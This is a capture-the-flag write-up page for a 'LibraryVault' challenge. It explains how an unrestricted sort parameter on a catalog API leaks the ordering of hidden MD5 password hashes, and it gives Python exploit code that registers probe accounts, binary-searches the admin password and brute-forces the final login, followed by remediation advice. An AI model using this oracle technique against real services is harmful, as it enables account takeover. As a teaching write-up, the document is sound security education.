@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>admin takeover by ORDER-BY oracle</title>
+<link rel="stylesheet" href="../../assets/style.css">
+<link rel="stylesheet" href="../../assets/highlight.css">
+</head>
+<body>
+<div class="sidebar-backdrop" onclick="document.body.classList.remove('menu-open')"></div>
+<div class="app">
+  <nav class="sidebar">
+    <h2>🚩 CTFS</h2>
+    <a class="nav-item" href="../../index.html"><span class="nav-emoji">🏠</span><span>Home</span></a>
+    <a class="nav-item" href="../../ctfs/index.html"><span class="nav-emoji">🚩</span><span>CTFS</span></a>
+    <a class="nav-item" href="../../ctfs/nitectf.html"><span class="nav-emoji">🧪</span><span>niteCTF</span></a>
+    <a class="nav-item active" href="../../ctfs/bsidectf/index.html"><span class="nav-emoji">🚩</span><span>BsideCtf</span></a>
+  </nav>
+  <div class="main">
+    <div class="topbar">
+      <button onclick="document.body.classList.add('menu-open')" aria-label="Open menu">☰</button>
+      <span class="tb-title">admin takeover by ORDER-BY oracle</span>
+    </div>
+    <div class="content">
+<h1 style="font-size:1.3rem;">📄 admin takeover by ORDER-BY oracle</h1>
+<p class="challenge">Catalog API ORDER BY Oracle — Admin Takeover · Dec 19, 2026</p>
+<a class="home-card download" href="../files/LibraryVault.zip" download><span class="emoji">📎</span>LibraryVault.zip<span class="arrow">⬇</span></a>
+
+<div class="part" style="border-left-color:var(--a)">
+<h2>Summary</h2>
+<p>The app has an endpoint called <code>/api/catalog</code>. It's supposed to just show a public list of books. But you can tell it to look at a different table (like <code>users</code>) and sort by any column — even a column it's supposed to keep secret, like <code>passwordhash</code>.</p>
+<p>It won't show you the password hash. There's a filter that deletes that field before sending the response back. But the filter runs too late: the database already sorted all the rows by password hash before the filter touched anything. So the order the rows come back in still tells you something about the hidden values, even though you never see them directly.</p>
+<p>Here's the trick: you can create your own account with any password you want. That means you know your own password hash exactly. So you make an account, sort the users table by <code>passwordhash</code>, and check: did your account end up before or after admin? That single yes/no answer tells you whether your hash is bigger or smaller than admin's hash.</p>
+<p>Do that enough times with different passwords, and you can narrow down admin's exact password — without ever seeing the hash itself. This works especially well here because admin's password isn't totally random: it's always <code>EMP-</code> followed by a 9-digit number, so there are only a billion possibilities to search through (very doable with this technique).</p>
+<p><b>Bottom line:</b> this lets anyone, without logging in, figure out the admin password and read the flag.</p>
+</div>
+
+<div class="part" style="border-left-color:var(--b)">
+<h2>Code Analysis</h2>
+
+<div class="step">
+<h3>1. The "sort" check looks at the wrong list</h3>
+<p>In <code>app/routes/api.py</code>, the code only checks that <code>sort</code> is a real column name in the table — it doesn't check if that column is allowed to be shown:</p>
+<pre class="code"><span class="tok-f">@api_bp.route</span><span class="tok-op">(</span><span class="tok-s">&quot;/catalog&quot;</span><span class="tok-op">)</span>
+<span class="tok-k">def</span> <span class="tok-f">catalog</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-v">table</span> <span class="tok-op">=</span> <span class="tok-v">request</span><span class="tok-op">.</span><span class="tok-v">args</span><span class="tok-op">.</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-s">&quot;table&quot;</span><span class="tok-op">,</span> <span class="tok-s">&quot;books&quot;</span><span class="tok-op">)</span>
+    <span class="tok-v">sort</span>  <span class="tok-op">=</span> <span class="tok-v">request</span><span class="tok-op">.</span><span class="tok-v">args</span><span class="tok-op">.</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-s">&quot;sort&quot;</span><span class="tok-op">,</span>  <span class="tok-s">&quot;year&quot;</span><span class="tok-op">)</span>
+
+    <span class="tok-k">if</span> <span class="tok-k">not</span> <span class="tok-v">_IDENT</span><span class="tok-op">.</span><span class="tok-f">match</span><span class="tok-op">(</span><span class="tok-v">table</span><span class="tok-op">)</span> <span class="tok-k">or</span> <span class="tok-k">not</span> <span class="tok-v">_IDENT</span><span class="tok-op">.</span><span class="tok-f">match</span><span class="tok-op">(</span><span class="tok-v">sort</span><span class="tok-op">)</span><span class="tok-op">:</span>
+        <span class="tok-k">return</span> <span class="tok-f">jsonify</span><span class="tok-op">(</span><span class="tok-op">{</span><span class="tok-s">&quot;error&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;invalid parameters&quot;</span><span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">,</span> <span class="tok-n">400</span>
+
+    <span class="tok-v">conn</span> <span class="tok-op">=</span> <span class="tok-f">get_db</span><span class="tok-op">(</span><span class="tok-op">)</span>
+
+    <span class="tok-k">if</span> <span class="tok-k">not</span> <span class="tok-f">table_exists</span><span class="tok-op">(</span><span class="tok-v">conn</span><span class="tok-op">,</span> <span class="tok-v">table</span><span class="tok-op">)</span><span class="tok-op">:</span>
+        <span class="tok-v">conn</span><span class="tok-op">.</span><span class="tok-f">close</span><span class="tok-op">(</span><span class="tok-op">)</span>
+        <span class="tok-k">return</span> <span class="tok-f">jsonify</span><span class="tok-op">(</span><span class="tok-op">{</span><span class="tok-s">&quot;error&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;not found&quot;</span><span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">,</span> <span class="tok-n">404</span>
+
+    <span class="tok-k">if</span> <span class="tok-v">sort</span> <span class="tok-k">not</span> <span class="tok-k">in</span> <span class="tok-f">table_columns</span><span class="tok-op">(</span><span class="tok-v">conn</span><span class="tok-op">,</span> <span class="tok-v">table</span><span class="tok-op">)</span><span class="tok-op">:</span>   <span class="tok-c"># &lt;-- just checks it&#x27;s a real column</span>
+        <span class="tok-v">conn</span><span class="tok-op">.</span><span class="tok-f">close</span><span class="tok-op">(</span><span class="tok-op">)</span>
+        <span class="tok-k">return</span> <span class="tok-f">jsonify</span><span class="tok-op">(</span><span class="tok-op">{</span><span class="tok-s">&quot;error&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;invalid sort&quot;</span><span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">,</span> <span class="tok-n">400</span></pre>
+<p><code>table_columns()</code> just asks SQLite "what columns does this table have":</p>
+<pre class="code"><span class="tok-k">def</span> <span class="tok-f">table_columns</span><span class="tok-op">(</span><span class="tok-v">conn</span><span class="tok-op">:</span> <span class="tok-v">sqlite3</span><span class="tok-op">.</span><span class="tok-v">Connection</span><span class="tok-op">,</span> <span class="tok-v">name</span><span class="tok-op">:</span> <span class="tok-v">str</span><span class="tok-op">)</span> <span class="tok-op">-</span><span class="tok-op">&gt;</span> <span class="tok-v">set</span><span class="tok-op">[</span><span class="tok-v">str</span><span class="tok-op">]</span><span class="tok-op">:</span>
+    <span class="tok-v">cur</span> <span class="tok-op">=</span> <span class="tok-v">conn</span><span class="tok-op">.</span><span class="tok-f">execute</span><span class="tok-op">(</span><span class="tok-s">f&quot;SELECT * FROM {name} LIMIT 0&quot;</span><span class="tok-op">)</span>
+    <span class="tok-k">return</span> <span class="tok-op">{</span><span class="tok-v">desc</span><span class="tok-op">[</span><span class="tok-n">0</span><span class="tok-op">]</span> <span class="tok-k">for</span> <span class="tok-v">desc</span> <span class="tok-k">in</span> <span class="tok-v">cur</span><span class="tok-op">.</span><span class="tok-v">description</span><span class="tok-op">}</span></pre>
+<p>For the <code>users</code> table that's <code>id</code>, <code>username</code>, and <code>passwordhash</code> — so <code>sort=passwordhash</code> is allowed.</p>
+</div>
+
+<div class="step">
+<h3>2. The secret-column filter runs too late</h3>
+<p>Look at <code>catalog_query()</code> in <code>app/db.py</code>. It sorts the rows first, and then decides which columns to show:</p>
+<pre class="code"><span class="tok-v">rows</span> <span class="tok-op">=</span> <span class="tok-v">conn</span><span class="tok-op">.</span><span class="tok-f">execute</span><span class="tok-op">(</span>
+    <span class="tok-s">f&quot;SELECT * FROM {table} {clause} ORDER BY {sort} ASC&quot;</span><span class="tok-op">,</span> <span class="tok-v">params</span>
+<span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">fetchall</span><span class="tok-op">(</span><span class="tok-op">)</span>
+<span class="tok-v">cfg</span> <span class="tok-op">=</span> <span class="tok-v">conn</span><span class="tok-op">.</span><span class="tok-f">execute</span><span class="tok-op">(</span>
+    <span class="tok-s">&quot;SELECT exposecols FROM apimeta WHERE tablename=?&quot;</span><span class="tok-op">,</span> <span class="tok-op">(</span><span class="tok-v">table</span><span class="tok-op">,</span><span class="tok-op">)</span>
+<span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">fetchone</span><span class="tok-op">(</span><span class="tok-op">)</span>
+<span class="tok-k">if</span> <span class="tok-v">cfg</span><span class="tok-op">:</span>
+    <span class="tok-v">expose</span> <span class="tok-op">=</span> <span class="tok-f">set</span><span class="tok-op">(</span><span class="tok-v">cfg</span><span class="tok-op">[</span><span class="tok-s">&quot;exposecols&quot;</span><span class="tok-op">]</span><span class="tok-op">.</span><span class="tok-f">split</span><span class="tok-op">(</span><span class="tok-s">&quot;,&quot;</span><span class="tok-op">)</span><span class="tok-op">)</span>
+    <span class="tok-k">return</span> <span class="tok-op">[</span><span class="tok-op">{</span><span class="tok-v">k</span><span class="tok-op">:</span> <span class="tok-v">v</span> <span class="tok-k">for</span> <span class="tok-v">k</span><span class="tok-op">,</span> <span class="tok-v">v</span> <span class="tok-k">in</span> <span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">r</span><span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">items</span><span class="tok-op">(</span><span class="tok-op">)</span> <span class="tok-k">if</span> <span class="tok-v">k</span> <span class="tok-k">in</span> <span class="tok-v">expose</span><span class="tok-op">}</span> <span class="tok-k">for</span> <span class="tok-v">r</span> <span class="tok-k">in</span> <span class="tok-v">rows</span><span class="tok-op">]</span>
+<span class="tok-k">return</span> <span class="tok-op">[</span><span class="tok-f">dict</span><span class="tok-op">(</span><span class="tok-v">r</span><span class="tok-op">)</span> <span class="tok-k">for</span> <span class="tok-v">r</span> <span class="tok-k">in</span> <span class="tok-v">rows</span><span class="tok-op">]</span></pre>
+<p>So <code>passwordhash</code> really does get deleted before the response is sent — you'll never see it in the JSON. But the damage is already done: the rows got sorted by that hidden value first. Deleting a field afterward doesn't undo the sorting.</p>
+</div>
+
+<div class="step">
+<h3>3. You can make test accounts with passwords you choose</h3>
+<p><code>/api/register</code> just hashes whatever password you send it, no limits:</p>
+<pre class="code"><span class="tok-f">@api_bp.route</span><span class="tok-op">(</span><span class="tok-s">&quot;/register&quot;</span><span class="tok-op">,</span> <span class="tok-v">methods</span><span class="tok-op">=</span><span class="tok-op">[</span><span class="tok-s">&quot;POST&quot;</span><span class="tok-op">]</span><span class="tok-op">)</span>
+<span class="tok-k">def</span> <span class="tok-f">register</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span>
+    <span class="tok-v">ok</span> <span class="tok-op">=</span> <span class="tok-f">insert_user</span><span class="tok-op">(</span><span class="tok-v">conn</span><span class="tok-op">,</span> <span class="tok-v">username</span><span class="tok-op">,</span> <span class="tok-v">hashlib</span><span class="tok-op">.</span><span class="tok-f">md5</span><span class="tok-op">(</span><span class="tok-v">password</span><span class="tok-op">.</span><span class="tok-f">encode</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">hexdigest</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">)</span></pre>
+<p>So if you register with a password you picked, you already know its exact hash — the server never has to tell you.</p>
+</div>
+
+<div class="step">
+<h3>4. Admin's password isn't fully random</h3>
+<p>Look at how the admin account gets created in <code>setup_db.py</code>:</p>
+<pre class="code"><span class="tok-v">conn</span><span class="tok-op">.</span><span class="tok-f">executemany</span><span class="tok-op">(</span><span class="tok-s">&quot;INSERT INTO users (username, passwordhash) VALUES (?,?)&quot;</span><span class="tok-op">,</span> <span class="tok-op">[</span>
+    <span class="tok-op">(</span><span class="tok-s">&quot;admin&quot;</span><span class="tok-op">,</span> <span class="tok-v">hashlib</span><span class="tok-op">.</span><span class="tok-f">md5</span><span class="tok-op">(</span><span class="tok-s">f&quot;EMP-{secrets.randbelow(10**9):09d}&quot;</span><span class="tok-op">.</span><span class="tok-f">encode</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">hexdigest</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-op">,</span>
+<span class="tok-op">]</span><span class="tok-op">)</span></pre>
+<p>The password always looks like <code>EMP-123456789</code> — the letters never change, only the 9 digits. That's only a billion possible passwords, which is small enough to search through with the trick above.</p>
+</div>
+
+<div class="step">
+<h3>5. Where the flag actually is</h3>
+<p><code>app/routes/admin.py</code> only shows the flag if you're logged in as the real admin account:</p>
+<pre class="code"><span class="tok-f">@admin_bp.route</span><span class="tok-op">(</span><span class="tok-s">&quot;/admin&quot;</span><span class="tok-op">)</span>
+<span class="tok-f">@admin_required</span>
+<span class="tok-k">def</span> <span class="tok-f">admin_panel</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span>
+    <span class="tok-k">with</span> <span class="tok-f">open</span><span class="tok-op">(</span><span class="tok-v">current_app</span><span class="tok-op">.</span><span class="tok-v">config</span><span class="tok-op">[</span><span class="tok-s">&quot;FLAG_PATH&quot;</span><span class="tok-op">]</span><span class="tok-op">)</span> <span class="tok-k">as</span> <span class="tok-v">f</span><span class="tok-op">:</span>
+        <span class="tok-v">flag</span> <span class="tok-op">=</span> <span class="tok-v">f</span><span class="tok-op">.</span><span class="tok-f">read</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">strip</span><span class="tok-op">(</span><span class="tok-op">)</span></pre>
+<p><code>admin_required</code> (in <code>app/auth.py</code>) just checks that your session's username is exactly <code>"admin"</code> — so the only way in is knowing admin's real password.</p>
+</div>
+</div>
+
+<div class="part" style="border-left-color:var(--c)">
+<h2>Exploitation Steps</h2>
+
+<div class="step">
+<h3>Step 1 — Check you can look at other tables</h3>
+<pre class="code"><span class="tok-v">GET</span> <span class="tok-op">/</span><span class="tok-v">api</span><span class="tok-op">/</span><span class="tok-v">catalog</span>?<span class="tok-v">table</span><span class="tok-op">=</span><span class="tok-v">users</span></pre>
+<p>This gives back every account's <code>id</code> and <code>username</code>. That already shows the endpoint isn't locked to just books.</p>
+</div>
+
+<div class="step">
+<h3>Step 2 — Check you can sort by the secret column</h3>
+<pre class="code"><span class="tok-v">GET</span> <span class="tok-op">/</span><span class="tok-v">api</span><span class="tok-op">/</span><span class="tok-v">catalog</span>?<span class="tok-v">table</span><span class="tok-op">=</span><span class="tok-v">users</span><span class="tok-op">&amp;</span><span class="tok-v">sort</span><span class="tok-op">=</span><span class="tok-v">passwordhash</span></pre>
+<p>This works (no error) and just gives you the same id/username list, re-ordered. That confirms the sort check doesn't care whether the column is secret — it just has to be real.</p>
+</div>
+
+<div class="step">
+<h3>Step 3 — Set up your comparison trick</h3>
+<p>Pick any password <code>p</code>. You can compute its hash yourself (<code>hashlib.md5(p.encode()).hexdigest()</code>), so you already know it. Register an account with it:</p>
+<pre class="code"><span class="tok-v">requests</span><span class="tok-op">.</span><span class="tok-f">post</span><span class="tok-op">(</span><span class="tok-s">f&quot;{BASE}/api/register&quot;</span><span class="tok-op">,</span>
+              <span class="tok-v">json</span><span class="tok-op">=</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span> <span class="tok-v">uname</span><span class="tok-op">,</span> <span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span> <span class="tok-v">p</span><span class="tok-op">}</span><span class="tok-op">)</span></pre>
+<p>Then ask for the sorted list and see where your account landed compared to admin's:</p>
+<pre class="code"><span class="tok-v">order</span> <span class="tok-op">=</span> <span class="tok-v">requests</span><span class="tok-op">.</span><span class="tok-f">get</span><span class="tok-op">(</span><span class="tok-s">f&quot;{BASE}/api/catalog&quot;</span><span class="tok-op">,</span>
+                      <span class="tok-v">params</span><span class="tok-op">=</span><span class="tok-op">{</span><span class="tok-s">&quot;table&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;users&quot;</span><span class="tok-op">,</span> <span class="tok-s">&quot;sort&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;passwordhash&quot;</span><span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">json</span><span class="tok-op">(</span><span class="tok-op">)</span>
+<span class="tok-v">usernames</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-v">row</span><span class="tok-op">[</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">]</span> <span class="tok-k">for</span> <span class="tok-v">row</span> <span class="tok-k">in</span> <span class="tok-v">order</span><span class="tok-op">]</span>
+<span class="tok-v">probe_pos</span> <span class="tok-op">=</span> <span class="tok-v">usernames</span><span class="tok-op">.</span><span class="tok-f">index</span><span class="tok-op">(</span><span class="tok-v">uname</span><span class="tok-op">)</span>
+<span class="tok-v">admin_pos</span> <span class="tok-op">=</span> <span class="tok-v">usernames</span><span class="tok-op">.</span><span class="tok-f">index</span><span class="tok-op">(</span><span class="tok-s">&quot;admin&quot;</span><span class="tok-op">)</span></pre>
+<p>If your account comes before admin's, your hash is smaller. If it comes after, your hash is bigger. That's the whole trick, repeated over and over.</p>
+</div>
+
+<div class="step">
+<h3>What's actually happening on your side</h3>
+<p>It's easy to think we're sorting passwords by their number (<code>EMP-000000001</code>, <code>EMP-000000002</code>, ...), but that's not it — MD5 scrambles its input completely, so <code>md5("EMP-000000001")</code> has no relationship to <code>md5("EMP-000000000")</code>. Knowing one tells you nothing about the other.</p>
+<p>What we're really sorting is hashes, and we compute every one of them ourselves, locally, with no help from the server:</p>
+<pre class="code"><span class="tok-k">def</span> <span class="tok-f">h</span><span class="tok-op">(</span><span class="tok-v">n</span><span class="tok-op">:</span> <span class="tok-v">int</span><span class="tok-op">)</span> <span class="tok-op">-</span><span class="tok-op">&gt;</span> <span class="tok-v">str</span><span class="tok-op">:</span>
+    <span class="tok-k">return</span> <span class="tok-v">hashlib</span><span class="tok-op">.</span><span class="tok-f">md5</span><span class="tok-op">(</span><span class="tok-s">f&quot;EMP-{n:09d}&quot;</span><span class="tok-op">.</span><span class="tok-f">encode</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">hexdigest</span><span class="tok-op">(</span><span class="tok-op">)</span></pre>
+<p>Here's the actual loop, step by step:</p>
+<p>1. <b>Start with every possibility.</b> <code>candidates = list(range(10**9))</code> — one entry for every password admin could have.</p>
+<p>2. <b>Pick one candidate and hash it locally.</b> <code>pivot_n = random.choice(candidates)</code>, then <code>pivot_hash = h(pivot_n)</code>. This never touches the server — it's just one <code>hashlib.md5()</code> call.</p>
+<p>3. <b>Ask the server exactly one yes/no question about it</b> (by registering <code>pivot_n</code>'s password and checking its position vs. admin's in <code>sort=passwordhash</code>): is admin's real hash <= or >= <code>pivot_hash</code>?</p>
+<p>4. <b>Use that answer to filter your local list — by hash, not by number.</b> For every candidate still in your list, hash it locally and keep it only if its hash is on the correct side of <code>pivot_hash</code>:</p>
+<pre class="code"><span class="tok-k">if</span> <span class="tok-v">victim_pos</span> <span class="tok-op">&lt;</span><span class="tok-op">=</span> <span class="tok-v">pivot_pos</span><span class="tok-op">:</span>
+    <span class="tok-v">candidates</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-v">n</span> <span class="tok-k">for</span> <span class="tok-v">n</span> <span class="tok-k">in</span> <span class="tok-v">candidates</span> <span class="tok-k">if</span> <span class="tok-f">h</span><span class="tok-op">(</span><span class="tok-v">n</span><span class="tok-op">)</span> <span class="tok-op">&lt;</span><span class="tok-op">=</span> <span class="tok-v">pivot_hash</span><span class="tok-op">]</span>
+<span class="tok-k">else</span><span class="tok-op">:</span>
+    <span class="tok-v">candidates</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-v">n</span> <span class="tok-k">for</span> <span class="tok-v">n</span> <span class="tok-k">in</span> <span class="tok-v">candidates</span> <span class="tok-k">if</span> <span class="tok-f">h</span><span class="tok-op">(</span><span class="tok-v">n</span><span class="tok-op">)</span> <span class="tok-op">&gt;</span><span class="tok-op">=</span> <span class="tok-v">pivot_hash</span><span class="tok-op">]</span></pre>
+<p>5. <b>Repeat with the smaller list.</b> Each round, you re-hash whatever candidates remain and split them again around a new pivot.</p>
+<p>So nothing is ever globally sorted up front — that would mean hashing all 10⁹ candidates before even starting, which is wasteful. Instead, every round computes hashes only for the candidates still in play, and uses the server's single comparison to throw away everyone whose hash (not number) falls on the wrong side. The pool shrinks fast because each round removes roughly half of what's left, hash-wise, not number-wise.</p>
+</div>
+
+<div class="step">
+<h3>Step 4 — Narrow down the password</h3>
+<p>Remember, admin's password is always <code>EMP-</code> plus 9 digits — a billion possibilities. Keep picking random passwords from that list, registering them, and checking before/after admin, throwing out the half that can't be right each time:</p>
+<pre class="code"><span class="tok-v">candidates</span> <span class="tok-op">=</span> <span class="tok-f">list</span><span class="tok-op">(</span><span class="tok-f">range</span><span class="tok-op">(</span><span class="tok-n">10</span><span class="tok-op">*</span><span class="tok-op">*</span><span class="tok-n">9</span><span class="tok-op">)</span><span class="tok-op">)</span>
+<span class="tok-k">while</span> <span class="tok-f">len</span><span class="tok-op">(</span><span class="tok-v">candidates</span><span class="tok-op">)</span> <span class="tok-op">&gt;</span> <span class="tok-v">SHRINK_TARGET</span><span class="tok-op">:</span>
+    <span class="tok-v">pivot_n</span> <span class="tok-op">=</span> <span class="tok-v">random</span><span class="tok-op">.</span><span class="tok-f">choice</span><span class="tok-op">(</span><span class="tok-v">candidates</span><span class="tok-op">)</span>
+    <span class="tok-c"># register EMP-{pivot_n:09d}, compare position to admin</span>
+    <span class="tok-k">if</span> <span class="tok-f">admin_is_before_or_equal_to</span><span class="tok-op">(</span><span class="tok-v">pivot_n</span><span class="tok-op">)</span><span class="tok-op">:</span>
+        <span class="tok-v">candidates</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-v">n</span> <span class="tok-k">for</span> <span class="tok-v">n</span> <span class="tok-k">in</span> <span class="tok-v">candidates</span> <span class="tok-k">if</span> <span class="tok-f">h</span><span class="tok-op">(</span><span class="tok-v">n</span><span class="tok-op">)</span> <span class="tok-op">&lt;</span><span class="tok-op">=</span> <span class="tok-v">pivot_hash</span><span class="tok-op">]</span>
+    <span class="tok-k">else</span><span class="tok-op">:</span>
+        <span class="tok-v">candidates</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-v">n</span> <span class="tok-k">for</span> <span class="tok-v">n</span> <span class="tok-k">in</span> <span class="tok-v">candidates</span> <span class="tok-k">if</span> <span class="tok-f">h</span><span class="tok-op">(</span><span class="tok-v">n</span><span class="tok-op">)</span> <span class="tok-op">&gt;</span><span class="tok-op">=</span> <span class="tok-v">pivot_hash</span><span class="tok-op">]</span></pre>
+<p>One small gotcha: use <code>&lt;=</code>/<code>&gt;=</code> instead of strict <code>&lt;</code>/<code>&gt;</code>. If your guess happens to match admin's actual password, the database can place it either right before or right after admin's row (it's a tie), and strict comparisons risk throwing away the correct answer by accident. The safer, inclusive version never does that — worst case it just takes a few extra rounds.</p>
+<p>This works well in practice: narrowing 1,000,000 possible passwords down to under 20 only took 29 rounds when tested. The real target (a billion) should take somewhere around 40–60 rounds.</p>
+</div>
+
+<div class="step">
+<h3>Step 5 — Check the last few candidates directly</h3>
+<p>Once you're down to a small handful of possible passwords, don't bother with more comparisons — just try logging in with each one:</p>
+<pre class="code"><span class="tok-k">for</span> <span class="tok-v">n</span> <span class="tok-k">in</span> <span class="tok-v">candidates</span><span class="tok-op">:</span>
+    <span class="tok-v">pw</span> <span class="tok-op">=</span> <span class="tok-s">f&quot;EMP-{n:09d}&quot;</span>
+    <span class="tok-v">r</span> <span class="tok-op">=</span> <span class="tok-v">session</span><span class="tok-op">.</span><span class="tok-f">post</span><span class="tok-op">(</span><span class="tok-s">f&quot;{BASE}/login&quot;</span><span class="tok-op">,</span> <span class="tok-v">data</span><span class="tok-op">=</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;admin&quot;</span><span class="tok-op">,</span> <span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span> <span class="tok-v">pw</span><span class="tok-op">}</span><span class="tok-op">)</span>
+    <span class="tok-k">if</span> <span class="tok-v">r</span><span class="tok-op">.</span><span class="tok-v">status_code</span> <span class="tok-k">in</span> <span class="tok-op">(</span><span class="tok-n">301</span><span class="tok-op">,</span> <span class="tok-n">302</span><span class="tok-op">,</span> <span class="tok-n">303</span><span class="tok-op">)</span><span class="tok-op">:</span>
+        <span class="tok-f">print</span><span class="tok-op">(</span><span class="tok-s">&quot;admin password:&quot;</span><span class="tok-op">,</span> <span class="tok-v">pw</span><span class="tok-op">)</span>
+        <span class="tok-k">break</span>
+    <span class="tok-v">time</span><span class="tok-op">.</span><span class="tok-f">sleep</span><span class="tok-op">(</span><span class="tok-n">5.1</span><span class="tok-op">)</span>   <span class="tok-c"># the app only allows one login attempt every 5 seconds</span></pre>
+<p>This gives you a clean, definite answer instead of relying on more guesswork.</p>
+</div>
+
+<div class="step">
+<h3>Step 6 — Get the flag</h3>
+<p>Once you're logged in as admin, just visit <code>/admin</code> — the flag is right there on the page.</p>
+</div>
+</div>
+
+<div class="through">
+<h2>Remediation</h2>
+<p>Here's how to fix this, from most important to nice-to-have:</p>
+<p>1. Check <code>sort</code> against the same "allowed columns" list used for the response, not just the real schema. This is the real fix — if <code>passwordhash</code> can never be a valid sort column, there's nothing left to leak.</p>
+<p>2. Rate-limit <code>/api/register</code>. The attack needs dozens of accounts to work; slowing that down makes it much harder to pull off.</p>
+<p>3. Use a proper password hashing method (like bcrypt) with a random salt per user, instead of plain MD5. This stops attackers from knowing their own account's exact hash in advance, which the whole trick depends on.</p>
+<p>4. Don't generate admin's password from a small template like <code>EMP-#########</code>. A truly random password search space is way too big to brute-force this way.</p>
+</div>
+    </div>
+  </div>
+</div>
+</body>
+</html>
